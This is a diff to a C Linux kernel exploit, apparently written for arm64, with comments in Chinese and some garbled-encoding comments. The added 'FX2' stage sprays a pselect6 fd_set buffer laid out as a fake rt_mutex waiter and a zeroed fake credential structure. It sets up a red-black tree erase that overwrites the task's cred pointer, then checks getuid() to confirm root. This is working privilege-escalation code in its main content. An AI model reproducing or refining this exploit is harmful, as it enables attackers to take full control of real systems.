@@ -147,6 +147,8 @@ static volatile int g_h_locked, g_h_unlock;
 static volatile int g_t1_go, g_t1_owns_l, g_t1_blocked_m1;
 static volatile int g_t2_go, g_t2_owns_m1, g_t2_done, g_t2_ret;
 static volatile int g_w_owns_bf, g_w_owns_m2, g_w_queued, g_w_returned, g_w_ret;
+static volatile uint64_t g_fx2_bits, g_fx2_cred;
+static volatile int g_fx2_go, g_fx2_uid = -12345;
 static volatile int g_stamp_go, g_w_stamped, g_stamp_ret, g_stamp_errno, g_stamp_rr;
 /* ★A173: rt_sigreturn 512B FP/SIMD 喷涂载体（sigframe.vregs 在 user uc+0x1e0） */
 static int g_sig_fill = 0;
@@ -1596,6 +1598,44 @@ static void stamp_waiter(void)
     /* â2641/2643: G12_STAMP_PS ââ pselect6 ç fd_set æ·è´æ¯æ æ ¡éªçæ è¦çåè¯­
      * ï¼å¬å¼ PoCï¼core_sys_select è¦çæ¬å waiterï¼
      * fs æ nfds å¨æåéï¼åæ¬ RLIMIT_NOFILE å¹¶æ fd å¨æå¼ï¼å¦å EBADF */
+    if (getenv("G12_STAMP_FX2")) {   /* ★A293: 指针写 task->cred = fake cred（uid@+4=0，CONFIG_USER_NS 关闭 ⇒ 不需要 user_ns） */
+        long nfds = 320;
+        size_t szf = (size_t)(((nfds + 63) / 64) * 8);
+        unsigned char *fs = (unsigned char *)calloc(1, szf * 3);
+        long boff = getenv("G12_BUF_OFF") ? strtol(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8;
+        uint64_t bits = (uint64_t)g_stack_base + (uint64_t)boff;
+        uint64_t waiter = bits + 0x08;
+        uint64_t cred = bits + 0x20;      /* fake cred（与 waiter 的 pi_tree 区共用，pi_tree 全 0 ⇒ uid/euid=0） */
+        uint64_t lk = bits + 0x58;        /* 假 rt_mutex：0x58..0x80 */
+        int k;
+        if (!fs || !g_task) { free(fs); return; }
+        { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
+        /* waiter->tree：parent = (task->cred - 8)|RED，right = fake cred，left = 0 */
+        *(uint64_t *)(fs + 0x08) = ((uint64_t)g_task + 0x7f8ULL - 8ULL) | 1ULL;
+        *(uint64_t *)(fs + 0x10) = cred;
+        *(uint64_t *)(fs + 0x18) = 0;
+        /* pi_tree 全 0（同时充当 cred 的 usage/uid/gid/suid/sgid/euid/egid/fsuid/fsgid = 0） */
+        *(uint64_t *)(fs + 0x20) = 0; *(uint64_t *)(fs + 0x28) = 0; *(uint64_t *)(fs + 0x30) = 0;
+        *(uint64_t *)(fs + 0x38) = g_task;     /* waiter->task（同时是 cred 的 fsgid/securebits 区，不用） */
+        *(uint64_t *)(fs + 0x40) = lk;         /* waiter->lock */
+        *(uint32_t *)(fs + 0x48) = 110;
+        *(uint64_t *)(fs + 0x50) = 0;
+        /* 假锁 */
+        *(uint64_t *)(fs + 0x58) = 0;
+        *(uint64_t *)(fs + 0x60) = 0;
+        *(uint64_t *)(fs + 0x68) = 0;
+        *(uint64_t *)(fs + 0x70) = waiter;     /* leftmost */
+        /* 0x78 起是 res_in（= in 位图 & ready）⇒ 由 fs[0..0x28) 控制，全 0 即 owner=0 */
+        for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY | O_WRONLY) < 0) break;
+        errno = 0;
+        { struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
+          long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
+          g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno; }
+        g_fx2_bits = bits; g_fx2_cred = cred;
+        g_w_stamped = 1; __sync_synchronize();
+        free(fs);
+        return;
+    }
     if (getenv("G12_STAMP_FX1")) {   /* ★A283: pselect(320) 全 waiter 喷涂（bits = waiter-0x08，KP1663 实测）
                                       * node 红节点 + parent=target-8 ⇒ rb_erase 干净写 target（无再平衡） */
         long nfds = 320;
@@ -2424,6 +2464,11 @@ static void *w_thr(void *a)
         /* ★A187: raise 与 park 之间不得有 syscall；park 用 pause()（真阻塞、浅帧），
          *        且此后**绝不进入 stamp_waiter()**（它的 syscall 会冲掉喷涂） */
         if (getenv("G12_PARK_SPIN")) {   /* A283: 纯用户态自旋 park —— pause() 的调度器帧会覆盖 waiter+0x00..0x27 */
+            if (getenv("G12_STAMP_FX2")) {   /* ★A293: 触发后由 W 自己 getuid()（cred 已被换成 fake） */
+                while (!g_fx2_go) __asm__ __volatile__("yield" ::: "memory");
+                g_fx2_uid = (int)syscall(SYS_getuid);
+                __sync_synchronize();
+            }
             g_w_stamped = 1; __sync_synchronize();
             for (;;) __asm__ __volatile__("yield" ::: "memory"); }
         for (;;) pause();
@@ -2841,6 +2886,10 @@ static int run_stage(uint64_t pc, uint64_t right)
         mark("stamp-main-done");
     }
     if (!waitms(&g_w_stamped, 3000)) { printf("[!] stage: W did not stamp\n"); stage_cleanup(g_fs); return 2; }
+    if (getenv("G12_STAMP_FX2")) {   /* ★A293: 触发前只需等喷涂完成 */
+        if (!waitms(&g_w_stamped, 3000)) mark("fx2-wait-stamped TIMEOUT");
+        else mark("fx2-stamped ok");
+    }
     if (getenv("G12_FX1_VERIFY")) {   /* ★A291: 等 W 喷涂完成再触发（否则链读到未喷涂的锁/waiter） */
         if (!waitms(&g_w_stamped, 3000)) mark("fx1-wait-stamped TIMEOUT");
         else mark("fx1-stamped ok");
@@ -2881,6 +2930,12 @@ static int run_stage(uint64_t pc, uint64_t right)
                   MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
         { char _b[96]; snprintf(_b, sizeof _b, "fx1-verify mmap0=%p errno=%d", m0, errno); mark(_b); }
         if (m0 != MAP_FAILED) { *(volatile int *)0x100 = 0x1234; mark("fx1-verify WROTE@0x100"); }
+    }
+    if (getenv("G12_STAMP_FX2")) {   /* ★A293: 触发已发生 ⇒ 让 W 报 getuid()（此时 cred 应已换成 fake） */
+        g_fx2_go = 1; __sync_synchronize();
+        { int i2; for (i2 = 0; i2 < 300 && g_fx2_uid == -12345; i2++) ms(10); }
+        { char _b[112]; snprintf(_b, sizeof _b, "fx2 uid=%d bits=%llx cred=%llx",
+              (int)g_fx2_uid, (unsigned long long)g_fx2_bits, (unsigned long long)g_fx2_cred); mark(_b); }
     }
     { char _b[80]; snprintf(_b, sizeof _b, "stamp-done ret=%d rr=%d errno=%d off=0x%x lock=%llx",
                             g_stamp_ret, g_stamp_rr, g_stamp_errno, g_soff_base,
